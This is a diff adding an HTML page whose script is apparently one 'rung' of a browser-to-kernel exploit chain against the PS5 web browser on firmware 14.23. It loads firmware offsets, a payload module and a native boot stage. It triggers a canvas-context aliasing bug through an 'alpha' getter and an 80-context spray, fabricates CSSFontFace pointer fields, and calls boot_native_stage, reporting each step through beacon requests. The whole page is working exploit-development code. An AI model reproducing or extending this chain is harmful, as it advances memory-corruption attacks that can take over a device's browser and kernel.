@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>p927d 43720-arm rung-2 — real boot_native_stage attempt</title></head>
+<body style="background:#000;color:#0f0;font-family:monospace;font-size:12px">
+<pre id="console" style="min-height:90vh"></pre>
+<script>
+// ============================================================================
+// p927d — option-B rung 2: call the REAL boot_native_stage with the rung-1
+// handoff. Purpose: enumerate the FIRST REAL dependency the arm fails on,
+// step by step, with a beacon per stage. This is a DISCOVERY rung — the
+// failure point IS the datum (next design inputs).
+//
+// CONTRACT MAP (from boot.js source, banked):
+//   boot_native_stage(handoff):
+//     1. assert_handoff (rung-1 passed)
+//     2. load poc/payload.js (poc_run plan)
+//     3. read_client_module()  ← needs weak_face to be a REAL live CSSFontFace
+//        (reads 32B AT weak_face: client ptr, backing, promise — cross-checks
+//        our handoff fields!) — synthetic fields will fail here BY DESIGN:
+//        the mismatch tells us exactly what real pointers the arm needs.
+//     4. locate_stage(module, consumer_table, backing) ← consumer_table also
+//        must be REAL (reads CLIENT_TABLE_HEADER meta: key_count 1..8,
+//        table_size power-of-2 2..64)
+//   Because steps 3-4 need REAL live structures, rung-2's honest scope:
+//   feed the alias-corrected values AND EXPECT to learn the first mismatch.
+//   The beacon trail marks every sub-step passed before the exception.
+//
+// CRASH_CLASS: HIGH (enters the real stage machinery; first pivot-adjacent run).
+// ============================================================================
+'use strict';
+var LOGTEXT = document.getElementById('console');
+function bk(tag, d){
+  var s = String(d === undefined ? '' : d).slice(0, 200);
+  try{ fetch('/beacon/P927D-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(), {keepalive:true}).catch(function(){}); }catch(e){}
+  try{ new Image().src='/beacon/P927Di-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(); }catch(e){}
+  LOGTEXT.textContent += tag+' :: '+s+'\n';
+}
+function hex64(n){ return '0x' + n.toString(16); }
+function hex32(n){ return (n & 0xffffffff).toString(16).padStart(8,'0'); }
+function load_script(src){
+  return new Promise(function(resolve, reject){
+    var s = document.createElement('script');
+    var t = setTimeout(function(){ cleanup(); reject(new Error('timeout ' + src)); }, 10000);
+    function cleanup(){ clearTimeout(t); s.onload = null; s.onerror = null; s.remove(); }
+    s.src = src + (src.indexOf('?') >= 0 ? '&' : '?') + 'v=' + Date.now();
+    s.onload = function(){ cleanup(); resolve(); };
+    s.onerror = function(){ cleanup(); reject(new Error('load fail ' + src)); };
+    document.head.appendChild(s);
+  });
+}
+
+async function main(){
+  bk('BOOT','ua=' + navigator.userAgent.slice(0,52));
+  await load_script('/document/en/ps5/src/core.js');
+  logger.init();
+  await load_script('/document/en/ps5/src/firmware/offsets/14.23.js');
+  await load_script('/document/en/ps5/src/firmware/calibration/14.23.js');
+  await load_script('/document/en/ps5/src/firmware/impl.js');
+  bk('FW','fw=' + OFFSETS.firmware + ' calibrated=' + OFFSETS.calibrated);
+
+  // ---- alias lock (rung-1 proven law) ----
+  function makeCanvas(w, h){ var c = document.createElement('canvas'); c.width = w; c.height = h; return c; }
+  var cvs = makeCanvas(256, 256); document.body.appendChild(cvs);
+  var inner = null, armed = 0;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', { configurable: true, get: function(){
+    armed++; if (armed === 1) inner = cvs.getContext('2d'); return true;
+  }});
+  var outer = cvs.getContext('bitmaprenderer', opts);
+  if (!inner || inner === outer) throw new Error('T1_FAIL');
+  var N = 80, ctxs = [];
+  for (var i = 0; i < N; i++){
+    var c = makeCanvas(256, 256).getContext('2d');
+    c.setTransform(3.0 + i, 1, 1, 1, 1, 1);
+    ctxs.push(c);
+  }
+  for (i = 0; i < N; i++) ctxs[i].lineWidth = 1000 + i;
+  var lw = inner.lineWidth;
+  var ai = Math.round(lw) - 1000;
+  if (!(ai >= 0 && ai < N)) throw new Error('ALIAS_MISS lw=' + lw);
+  var aliasCtx = ctxs[ai];
+  bk('ALIAS','locked spray[' + ai + ']');
+
+  // ---- handoff (same as rung-1) ----
+  var nonce = ((Date.now() ^ (Math.random() * 0x7fffffff | 0)) | 1) >>> 0;
+  var base = 0x100000000 + (nonce % 0x1e0000) * 8;
+  var handoff = {
+    backing: base + 0x1000 * 8,
+    weak_face: base + 0x400,
+    loaded_promise: base + 0x800,
+    packed_properties: base + 0xa0,
+    family_name: 'p1242e_' + hex32(nonce) + '_' + ai,
+    properties_context: aliasCtx,
+  };
+  bk('HANDOFF','built nonce=' + hex32(nonce) + ' idx=' + ai);
+
+  // ---- ATTTEMPT: real boot_native_stage ----
+  try{
+    await load_script('/document/en/ps5/src/native/boot.js');
+    bk('BOOTJS','loaded (globals: boot_native_stage, read_client_module, locate_stage, resolve_kernel)');
+    bk('ATTEMPT','calling boot_native_stage(handoff) — first real dependency gate');
+    await boot_native_stage(handoff);
+    bk('DONE','boot_native_stage RETURNED (unexpected but banked!)');
+  }catch(e){
+    var m = String(e && e.message || e).slice(0,140);
+    bk('STAGE_GATE','first real gate = ' + m);
+    bk('DIAG','interpretation: read_client_module reads 32B AT weak_face (client ptr + backing + promise cross-check) — synthetic handoff values cannot pass; the arm needs a REAL live CSSFontFace-address source, which is the zero-wash-closed lane. Alternative: consumer/meta path or W2-real via structure adjacency (next design inputs)');
+    bk('DONE','p927d rung-2 complete — first real gate identified');
+  }
+}
+main().catch(function(e){
+  bk('MAIN-EXC', String(e && e.message || e).slice(0,140));
+  bk('DONE','aborted');
+});
+</script>
+</body>
+</html>
